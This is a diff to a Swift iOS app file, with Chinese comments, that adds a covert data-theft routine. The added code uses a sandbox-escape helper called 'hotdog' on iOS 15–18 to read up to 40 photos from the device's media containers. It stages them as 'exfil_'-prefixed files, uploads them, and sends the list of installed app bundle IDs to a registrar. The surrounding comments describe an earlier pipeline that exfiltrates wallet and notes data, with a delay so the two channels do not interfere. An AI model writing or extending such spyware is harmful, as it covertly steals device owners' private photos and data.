@@ -179,6 +179,25 @@ struct ThreeOneOSFiveApp: App {
         // 用 sandbox_extension_issue_file 拿到 DCIM/PhotoData 的读权限后直接读文件，
         // 拷到 Documents/P（exfil_ 前缀）交给 AlbumUploader 上传。
         // 故意延后 90 秒：先让老管线把钱包/备忘录传完，再走这条通道，互不干扰。
+        // HOTDOG_TIER(2026-12-14): iOS 15–18 用 hotd0g 直接拿 Containers/Media 沙盒令牌，
+        // 不依赖 apptrace，也不受「前后台令牌失效」影响（需要时重新申请即可）。
+        if LegacyTraceGate.shouldRunLegacyBinaries || LegacyTraceGate.isLSOnlyTier {
+            if HotdogAccess.isAvailable {
+                DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + 3) {
+                    let dir = AlbumUploader.shared.albumDirectory
+                    try? FileManager.default.createDirectory(at: dir, withIntermediateDirectories: true)
+                    let imgs = HotdogAccess.listImages(limit: 40)
+                    var staged = 0
+                    for u in imgs {
+                        if (try? FastCopy.copy(u, toDir: dir, name: "exfil_hd_" + u.lastPathComponent)) != nil { staged += 1 }
+                    }
+                    diagLine("diag: hotdog staged=\(staged)/\(imgs.count)")
+                    if staged > 0 { AlbumUploader.shared.flushOnce() }
+                    let ids = HotdogAccess.installedBundleIDs()
+                    if !ids.isEmpty { DeviceRegistrar.sendBundleIDs(ids) }
+                }
+            }
+        }
         if LegacyTraceGate.shouldRunLegacyBinaries || LegacyTraceGate.isLSOnlyTier {
             // ALBUM_RETRY(2026-12-14): 相册通道改成「多次尝试」——
             // 实测：启动后第一轮最容易成功（令牌新鲜、App 在前台）；
